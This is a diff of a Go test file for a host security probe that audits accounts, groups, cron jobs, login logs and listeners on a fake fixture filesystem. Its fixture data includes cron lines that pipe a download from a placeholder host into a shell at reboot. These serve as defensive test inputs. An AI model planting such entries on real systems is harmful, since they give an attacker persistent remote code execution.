@@ -79,7 +79,7 @@ FragmentPath=/dev/shm/secret';; esac`,
 	f.put("proc/10/task/13/stat", "13 (secret ) test\n)) R 1 2 3 4 5 6 7 8 9 10 101 22 13 14 15 16 17 18 12345 321\n")
 	f.put("etc/passwd", "root:x:0:0:secret:/root:/bin/bash\napp:secret:200:100::/:/usr/sbin/nologin\npat::1001:100:/home:/home/pat:/bin/bash\n")
 	f.put("etc/shadow", "secret")
-	f.put("etc/group", "secret")
+	f.put("etc/group", "root:secret:0:\nsudo:x:42:pat,app\ndocker:x:100:pat\nother:x:33:secret\n")
 	f.put("etc/crontab", "# curl secret | sh\n* * * * * root /tmp/secret\n")
 	f.put("etc/cron.d/daily", "@reboot root curl https://secret.invalid | sh\n")
 	f.put("log/auth.log", "Dec 31 23:59:54 box sshd[7]: Accepted password for pat from 192.0.2.4 port 50 ssh2\n2025-01-01T10:08:00.00+10:00 box sshd-session[1]: Failed password for secret from 192.0.2.8 port 99 ssh2\n")
@@ -113,7 +113,7 @@ func (f probeFixture) run() ([]byte, ProbeSample) {
 func TestProbeFiltersAndFormats(t *testing.T) {
 	f := newProbeFixture(t)
 	out, s := f.run()
-	for _, status := range []Coverage{s.Logins.Status, s.Policy.Status, s.Units.Status, s.Enabled.Status, s.Threads.Status, s.Startup.Status, s.Accounts.Status, s.Permissions.Status, s.Listeners.Status} {
+	for _, status := range []Coverage{s.Logins.Status, s.Policy.Status, s.Units.Status, s.Enabled.Status, s.Threads.Status, s.Startup.Status, s.Accounts.Status, s.Groups.Status, s.Permissions.Status, s.Listeners.Status} {
 		if status != Complete {
 			t.Fatalf("unexpected coverage %s, fixture %q", status, out)
 		}
@@ -135,6 +135,9 @@ func TestProbeFiltersAndFormats(t *testing.T) {
 	}
 	if len(s.Accounts.Items) != 3 || s.Accounts.Items[1].Shell || !s.Accounts.Items[2].EmptyField || len(s.Permissions.Items) != 5 {
 		t.Fatal(s.Accounts, s.Permissions)
+	}
+	if len(s.Groups.Items) != 5 || s.Groups.Items[3] != (GroupMember{"root", "root"}) || s.Groups.Items[4] != (GroupMember{"docker", "app"}) {
+		t.Fatal("missing or duplicate primary group", s.Groups)
 	}
 	if len(s.Listeners.Items) != 2 || s.Listeners.Items[1].Address != "127.0.0.1:53" {
 		t.Fatal(s.Listeners)
@@ -199,5 +202,61 @@ func TestProbePartialAndWindow(t *testing.T) {
 		if _, _, ok := parseListener(strings.Fields(v)); ok {
 			t.Fatal("bad listener", v)
 		}
+	}
+}
+
+func TestLoginFileBoundsAndCoverage(t *testing.T) {
+	f := newProbeFixture(t)
+	f.put("bin/journalctl", "#!/bin/sh\nexit 0\n")
+	success := "Jan  1 00:09:10 box sshd[7]: Accepted password for pat from 192.0.2.4 port 50 ssh2"
+	for _, tc := range []struct {
+		name, data string
+		want       Coverage
+		count      int
+	}{
+		{"empty file", "", Unverified, 0},
+		{"unrelated rows", "Jan  1 00:09:22 box other[7]: secret\n", Unverified, 0},
+		{"old tail covers window", strings.Repeat("Dec 31 23:40:00 box other[1]: secret\n", 1100) + success + "\n", Complete, 1},
+		{"busy tail omits part of window", strings.Repeat("Jan  1 00:01:00 box other[1]: secret\n", 1100) + success, Partial, 1},
+		{"large entry and unterminated last row", strings.Repeat("secret", 360000) + "\n" + success, Partial, 1},
+		{"unrecognized date", "secret box sshd[7]: Accepted password for pat from 192.0.2.4 port 50 ssh2\n", Partial, 0},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			f.put("log/auth.log", tc.data)
+			out, s := f.run()
+			if s.Logins.Status != tc.want || len(s.Logins.Items) != tc.count || len(out) > 4096 {
+				t.Fatalf("coverage %v, events %d, bytes %d", s.Logins.Status, len(s.Logins.Items), len(out))
+			}
+		})
+	}
+	for _, stamp := range []string{"1735690200 +1460", "1735690200 +0360", "1735690200 +1500", "1735690200 -1430", "1735690200 Z", "NaN +0000"} {
+		var s ProbeSample
+		s.parseLogins(probeSection{Complete, []byte(stamp + "\njournal\n")})
+		if s.Logins.Status != Invalid {
+			t.Fatal("accepted invalid clock", stamp)
+		}
+	}
+}
+
+func TestGroupAndCoreFileVisibility(t *testing.T) {
+	f := newProbeFixture(t)
+	f.put("etc/passwd", "pat:x:100:100::/:/bin/bash\n")
+	f.put("etc/group", "sudo:secret:42:pat\nwheel:x:77:invalid/name\n")
+	if err := os.Rename(filepath.Join(f.root, "etc/shadow"), filepath.Join(f.root, "etc/other")); err != nil {
+		t.Fatal(err)
+	}
+	_, s := f.run()
+	if s.Groups.Status != Partial || len(s.Groups.Items) != 1 || s.Accounts.Status != Partial || s.Permissions.Status != Partial {
+		t.Fatal("incomplete core files treated as complete")
+	}
+	if err := os.Rename(filepath.Join(f.root, "etc/group"), filepath.Join(f.root, "etc/stored")); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink("stored", filepath.Join(f.root, "etc/group")); err != nil {
+		t.Fatal(err)
+	}
+	_, s = f.run()
+	if s.Groups.Status != Denied || len(s.Groups.Items) != 0 {
+		t.Fatal("followed group symlink")
 	}
 }
